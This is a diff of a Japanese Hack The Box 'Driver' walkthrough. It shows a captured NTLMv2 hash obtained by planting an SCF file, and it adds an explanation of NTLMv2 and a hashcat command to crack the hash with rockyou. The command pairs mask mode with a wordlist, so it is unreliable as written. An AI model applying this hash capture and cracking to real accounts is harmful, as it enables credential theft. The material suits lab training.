@@ -137,6 +137,12 @@ hash.scfをアップロードすることで、Box側で自動実行され、res
 [SMB] NTLMv2 Hash     : tony::DRIVER:04593f70656544ac:51A23C5FB34C76251F63459CA90F2B4B:01010000000000004AE67D317E1BD801062E514EB634E9A200000000020000000000000000000000
 ```
 
+#NTLMv2 はMicrosoftのServer-Client間で使われているCharange-response認証方式とのこと。( [参照](https://e-words.jp/w/NTLM%E8%AA%8D%E8%A8%BC.html))
+
+```text
+┌──(kali㉿kali)-[~/htb/driver]
+└─$ hashcat -m 5600 -a 3 NTLMv2-hash.txt /usr/share/wordlists/rockyou.txt 
+```
 ### SMBに繋いでみる。
 ```text
 ┌─[htb-meruneru@htb-4ygdk8b8dx]─[~]
